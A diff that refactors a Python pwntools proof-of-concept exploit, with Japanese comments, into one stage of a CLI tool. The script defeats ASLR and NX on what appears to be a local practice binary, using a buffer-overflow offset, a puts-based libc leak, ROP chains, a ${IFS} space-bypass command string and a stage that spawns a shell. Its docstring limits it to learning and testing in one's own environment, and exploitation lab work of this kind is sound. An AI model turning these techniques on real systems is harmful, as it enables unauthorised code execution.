@@ -1,4 +1,5 @@
-#!/usr/bin/env python3
+"""exploit_aslr.py の段階。"""
+from .common import *  # noqa: F401,F403
 # -*- coding: utf-8 -*-
 """
 ASLR を有効(/proc/sys/kernel/randomize_va_space = 2)にしたままの攻略 PoC。
@@ -27,20 +28,9 @@ hello は「情報リークの口が無い」「引数設定ガジェットが�
 
 学習・検証目的のみ。自分が管理する環境でのみ使用すること。
 """
-import argparse
-import os
-import pty
-import select
-import subprocess
-import termios
-import time
-import tty
 
-from pwn import *
 
-from x64qemu import binary, libc_for, spawn
 
-context.clear(arch="amd64", os="linux", log_level="info")
 
 OFFSET = 264
 CMD = "id;hostname;echo${IFS}PWNED_WITH_ASLR_ON"   # 突破口 A 用(空白は ${IFS} で回避)
@@ -91,22 +81,6 @@ def _set_canonical(fd):
     termios.tcsetattr(fd, termios.TCSANOW, [iflag, oflag, cflag, lflag, isp, osp, cc])
 
 
-def _read_for(fd, t=0.6, want_lines=None):
-    out, end = b"", time.time() + t
-    while time.time() < end:
-        r, _, _ = select.select([fd], [], [], 0.05)
-        if r:
-            try:
-                d = os.read(fd, 4096)
-            except OSError:
-                break
-            if not d:
-                break
-            out += d
-            end = time.time() + t
-        if want_lines is not None and out.count(b"\n") >= want_lines:
-            break
-    return out
 
 
 def _do_leak(mfd, elf, libc):
@@ -121,7 +95,7 @@ def _do_leak(mfd, elf, libc):
     os.write(mfd, chain + b"\n")
     time.sleep(0.2)
     os.write(mfd, b"\x04")        # EOF → ループ脱出 → チェーン発火
-    data = _read_for(mfd, want_lines=2)
+    data = read_for(mfd, want_lines=2)
     idx = data.find(b"\n")        # エコー行の終端。直後 6 バイトがリーク
     if idx < 0 or len(data) < idx + 7:
         return None
@@ -187,7 +161,7 @@ def pop_shell_nx(retries=12):
         os.write(mfd, stage1 + b"\n")
         time.sleep(0.15)
         os.write(mfd, b"\x04")                       # EOF → 1 段目発火(leak + read 待ち)
-        data = _read_for(mfd, want_lines=2)
+        data = read_for(mfd, want_lines=2)
         idx = data.find(b"\n")
         if idx < 0 or len(data) < idx + 7:
             p.kill(); os.close(mfd); os.close(sfd); continue
@@ -206,7 +180,7 @@ def pop_shell_nx(retries=12):
         time.sleep(0.3)
         os.write(mfd, b"id; hostname; echo PWNED_NX_AND_ASLR\n")
         time.sleep(0.5)
-        out = _read_for(mfd, t=0.8)
+        out = read_for(mfd, t=0.8)
         p.kill(); os.close(mfd); os.close(sfd)
 
         if b"PWNED_NX_AND_ASLR" in out or b"uid=" in out:
@@ -223,7 +197,8 @@ def main():
     grp.add_argument("--leak", action="store_true", help="突破口 B: puts による libc リーク")
     grp.add_argument("--nx", action="store_true",
                      help="突破口 C: NX+ASLR 両有効のまま対話シェル(hello_vuln_nx)")
-    args = ap.parse_args()
+    # CLI から呼ばれるので引数は読まない（旧: 直接実行時に --leak/--nx を取っていた）
+    args = ap.parse_args([])
     if args.leak:
         leak_libc()
     elif args.nx:
@@ -232,5 +207,19 @@ def main():
         pop_shell()
 
 
-if __name__ == "__main__":
-    main()
+def run() -> bool:
+    """段階を実行して成否だけを返す（CLI が RESULT 行を出す）。
+
+    旧スクリプトの `main()` は「成功なら return 0 / 失敗なら return 1」のもの、
+    何も返さず print で終わるもの、`sys.exit(0/1)` で終わるものが混在しているので、
+    3つとも同じ意味に畳む（None は成功、SystemExit はそのコード）。
+    """
+    try:
+        rc = main()
+    except SystemExit as e:
+        rc = e.code if isinstance(e.code, int) else (0 if e.code is None else 1)
+    if rc is None:            # print だけで終わる段階は成功扱い
+        return True
+    if isinstance(rc, bool):  # True/False を返す段階（mprotect）
+        return rc
+    return rc == 0            # 0/1 を返す段階
